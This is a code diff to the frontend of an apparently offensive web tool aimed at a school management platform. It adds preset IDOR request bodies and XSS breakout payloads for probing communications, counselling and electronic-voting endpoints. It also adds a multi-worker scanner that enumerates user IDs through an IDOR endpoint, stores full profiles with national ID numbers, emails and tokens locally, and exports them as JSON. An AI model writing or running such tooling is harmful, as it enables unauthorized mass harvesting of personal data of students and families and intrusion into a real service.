@@ -511,9 +511,26 @@ $("#profile-close").onclick=()=>$("#profile-mask").classList.remove("show");
 $("#profile-mask").onclick=e=>{if(e.target.id==="profile-mask")$("#profile-mask").classList.remove("show")};
 
 /* generic helpers for modules */
-const gen=(path,label,hint,extra="")=>()=>{panel.innerHTML=hint(`Ejecuta <code>${path}</code>.`)+
+const GEN_BODIES={
+  "/api/idor/comms":{idestudiante:"245",idusuario:0,nombrebusqueda:"Bandeja"},
+  "/api/idor/dece":{id:"261"},
+  "/api/idor/dece/directory":{id:"261"},
+  "/api/probe/reflect":{path:"/public/comunicacionesenviarbandejarepresentante",param:"nombrebusqueda",payload:"');window.name=1;//",
+    params:{idestudiante:"261",idusuario:0,estado:0,tipo:0,materia:0,desdecomunicacion:0,curso:0,idprofesor:0}},
+  "/api/probe/route-xss":{path:"/public/votoelectronico/{id}",payload:"';}window.name=1;function z(){'"},
+  "/api/probe/debug":{},
+  "/api/probe/whoops":{},
+  "/api/probe/headers":{},
+  "/api/probe/fingerprint":{fingerprint:"jarx-probe"},
+  "/api/probe/cambiadatos":{mode:"inspect",id:"541"},
+  "/api/probe/voting":{mode:"page",path:"/public/votoelectronico/261"},
+  "/api/probe/cors":{},
+  "/api/admin/audit":{},
+  "/api/admin/sessions":{},
+};
+const gen=(path,label,hint)=>()=>{panel.innerHTML=hint(`Ejecuta <code>${path}</code>.`)+
   `<button class="btn" id="g-go">${label}</button>`+resBox();
-  $("#g-go").onclick=()=>run(async()=>showResult(pretty(await api(path,{}))),label)};
+  $("#g-go").onclick=()=>run(async()=>showResult(pretty(await api(path,GEN_BODIES[path]||{}))),label)};
 
 /* ── MODULES ── */
 const MODULES={};
@@ -691,17 +708,85 @@ MODULES.ue_students=()=>{panel.innerHTML=hint("Estudiantes guardados de <code>"+
     $("#eu-list").querySelectorAll("[data-sid]").forEach(e=>e.onclick=()=>run(()=>api("/api/users/"+e.dataset.sid,null,"GET").then(x=>x.ok?showProfile(x.data):toast("No encontrado","err"))));
   });
   $("#eu-go").onclick=load;$("#eu-q").addEventListener("input",load);load()};
-MODULES.users=()=>{panel.innerHTML=hint("Almacén local de perfiles capturados.")+
-  field("Buscar",`<input type="text" id="us-q" placeholder="ID, nombre, cédula, login">`+`<div id="us-list"></div>`;
-  const load=()=>{const q=$("#us-q").value.toLowerCase().trim();const all=jarxAll().filter(u=>!q||
-    [u.id,u.login,u.nombresusu,u.apellidosusu,u.cedulausu].some(v=>String(v||"").toLowerCase().includes(q)));
+const USERS_STORE_KEY="jarx_store_v2";
+const UsersStore={
+  load(){try{return JSON.parse(localStorage.getItem(USERS_STORE_KEY)||'{"users":{}}')}catch{return{users:{}}}},
+  save(d){try{localStorage.setItem(USERS_STORE_KEY,JSON.stringify(d))}catch(e){console.error(e)}},
+  all(){return Object.values(this.load().users)},
+  get(id){return this.load().users[String(id)]||null},
+  has(id){return !!this.get(id)},
+  put(p){if(!p||!p.id)return null;const d=this.load();const rec={...p,_captured_at:new Date().toISOString()};
+    d.users[String(p.id)]=rec;this.save(d);return rec},
+  remove(id){const d=this.load();delete d.users[String(id)];this.save(d)},
+  clear(){this.save({users:{}})},
+  export(){return JSON.stringify(this.load(),null,2)},
+  import(text){const d=JSON.parse(text);if(!d||!d.users)throw Error("formato inválido");
+    const cur=this.load();Object.assign(cur.users,d.users);this.save(cur);return Object.keys(d.users).length},
+};
+let US_STOP=false;
+MODULES.users=()=>{
+  panel.innerHTML=`<div class="hero"><h3>Almacén de usuarios <span class="tag info">${UsersStore.all().length}</span></h3>
+    <p>Captura registros completos vía <code>/buscarusuario/{id}</code> y guárdalos localmente. Cada ID es clave única.</p></div>
+   <div class="card"><h3>Escanear</h3>
+     <label>Modo</label><select id="us-mode"><option value="range">Rango</option><option value="list">Lista</option><option value="single">Un ID</option></select>
+     <div id="us-rb" class="row"><div>${field("Desde",`<input type="number" id="us-a" value="1">`)}</div><div>${field("Hasta",`<input type="number" id="us-b" value="100">`)}</div></div>
+     <div id="us-lb" style="display:none">${field("IDs",`<input type="text" id="us-ids" placeholder="1, 42, 245">`)}</div>
+     <div id="us-sb" style="display:none">${field("ID",`<input type="number" id="us-one" value="1">`)}</div>
+     <div class="row"><div>${field("Workers",`<input type="number" id="us-w" value="3" min="1" max="8">`)}</div>
+     <div>${field("Delay ms",`<input type="number" id="us-d" value="60" min="0">`)}</div></div>
+     <label class="check"><input type="checkbox" id="us-skip" checked> Saltar ya guardados</label>
+     <div class="btn-row"><button class="btn green" id="us-go">ESCANEAR</button><button class="btn red" id="us-stop">Detener</button></div>
+     <div id="us-prog" class="hint"></div></div>
+   <div class="card"><h3>Filtros y acciones</h3>
+     <div class="row"><div>${field("Buscar",`<input type="text" id="us-q" placeholder="ID, login, cédula, nombre">`)}</div>
+     <div>${field("Orden",`<select id="us-sort"><option value="id">ID ↑</option><option value="id_desc">ID ↓</option><option value="login">login</option><option value="recent">reciente</option></select>`)}</div></div>
+     <div class="btn-row"><button class="btn ghost sm" id="us-exp">Exportar JSON</button><button class="btn ghost sm" id="us-imp">Importar JSON</button>
+     <button class="btn ghost sm" id="us-cp">Copiar todo</button><button class="btn red sm" id="us-clr">Borrar todo</button></div>
+     <input type="file" id="us-file" accept=".json" style="display:none">
+   </div><div id="us-list"></div>`;
+  const sync=()=>{const m=$("#us-mode").value;$("#us-rb").style.display=m==="range"?"":"none";
+    $("#us-lb").style.display=m==="list"?"":"none";$("#us-sb").style.display=m==="single"?"":"none"};
+  $("#us-mode").onchange=sync;sync();
+  const renderList=()=>{
+    const q=$("#us-q").value.toLowerCase().trim(),s=$("#us-sort").value;
+    let all=UsersStore.all().filter(u=>!q||[u.id,u.login,u.cedulausu,u.emailusu,u.nombresusu,u.apellidosusu]
+      .some(v=>String(v||"").toLowerCase().includes(q)));
+    if(s==="id_desc")all.sort((a,b)=>b.id-a.id);else if(s==="login")all.sort((a,b)=>String(a.login||"").localeCompare(String(b.login||"")));
+    else if(s==="recent")all.sort((a,b)=>String(b._captured_at||"").localeCompare(String(a._captured_at||"")));
+    else all.sort((a,b)=>a.id-b.id);
     $("#us-list").innerHTML=all.length?`<div class="group">`+all.map(u=>`<div class="row-cell" data-id="${u.id}" style="cursor:pointer">
-      <span class="cell-ico">${u.id}</span><span class="cell-body"><span class="cell-title">${esc(u.nombresusu||"")} ${esc(u.apellidosusu||"")}</span>
-      <span class="cell-sub">${esc(u.cedulausu||"—")} · ${esc(u.login||"—")}</span></span>
+      <span class="cell-ico">${u.id}</span><span class="cell-body"><span class="cell-title">${esc(u.login||"(sin login)")} · ${esc(u.nombresusu||"")} ${esc(u.apellidosusu||"")}</span>
+      <span class="cell-sub">CI ${esc(u.cedulausu||"—")} · perfil ${u.idperfil??"—"}</span></span>
       ${u.token?'<span class="tag bad">TOKEN</span>':""}</div>`).join("")+`</div>`:`<div class="card"><p>Sin usuarios guardados.</p></div>`;
-    $("#us-list").querySelectorAll("[data-id]").forEach(e=>e.onclick=()=>showProfile(jarxAll().find(x=>String(x.id)===e.dataset.id)));
+    $("#us-list").querySelectorAll("[data-id]").forEach(e=>e.onclick=()=>showProfile(UsersStore.get(e.dataset.id)));
   };
-  $("#us-q").addEventListener("input",load);load()};
+  $("#us-q").oninput=renderList;$("#us-sort").onchange=renderList;
+  $("#us-exp").onclick=()=>{const b=new Blob([UsersStore.export()],{type:"application/json"});const a=document.createElement("a");
+    a.href=URL.createObjectURL(b);a.download="users_store.json";a.click();toast("Exportado","ok")};
+  $("#us-imp").onclick=()=>$("#us-file").click();
+  $("#us-file").onchange=async e=>{const f=e.target.files[0];if(f){try{const n=UsersStore.import(await f.text());toast(n+" importados","ok");renderList()}catch{toast("JSON inválido","err")}}};
+  $("#us-cp").onclick=()=>navigator.clipboard.writeText(UsersStore.export()).then(()=>toast("Copiado","ok"));
+  $("#us-clr").onclick=()=>{UsersStore.clear();renderList();toast("Borrado","info")};
+  $("#us-stop").onclick=()=>{US_STOP=true;toast("Deteniendo…","info")};
+  $("#us-go").onclick=()=>run(async()=>{
+    US_STOP=false;const m=$("#us-mode").value;let ids=[];
+    if(m==="range"){const a=+$("#us-a").value,b=+$("#us-b").value;for(let i=Math.min(a,b);i<=Math.max(a,b);i++)ids.push(String(i))}
+    else if(m==="list")ids=$("#us-ids").value.split(/[,\s]+/).filter(Boolean);
+    else ids=[$("#us-one").value.trim()];
+    const w=Math.min(8,Math.max(1,+$("#us-w").value||3)),dl=+$("#us-d").value||0,skip=$("#us-skip").checked;
+    const q=ids.slice(),stats={ok:0,skip:0,err:0,done:0};
+    const worker=async()=>{while(q.length&&!US_STOP){const id=q.shift();
+      if(skip&&UsersStore.has(id)){stats.skip++;stats.done++;continue}
+      const r=await api("/api/idor/user",{id});
+      if(r.ok&&r.parsed?.id){UsersStore.put(r.parsed);stats.ok++}else stats.err++;
+      stats.done++;$("#us-prog").textContent=`${stats.done}/${ids.length} · ok=${stats.ok} skip=${stats.skip} err=${stats.err}`;
+      if(dl)await new Promise(z=>setTimeout(z,dl));
+    }};
+    await Promise.all(Array.from({length:Math.min(w,q.length||1)},worker));
+    renderList();toast(`ok=${stats.ok} skip=${stats.skip} err=${stats.err}`,"ok");
+  },"Escaneando…");
+  renderList();
+};
 MODULES.raid=()=>{panel.innerHTML=hint("Cadenas guiadas.")+field("Cadena",`<select id="ra-s"><option value="admin">Token admin</option><option value="check">Revisión</option></select>`)+
   `<button class="btn" id="ra-go">Ejecutar</button>`+resBox();
   $("#ra-go").onclick=()=>run(async()=>{
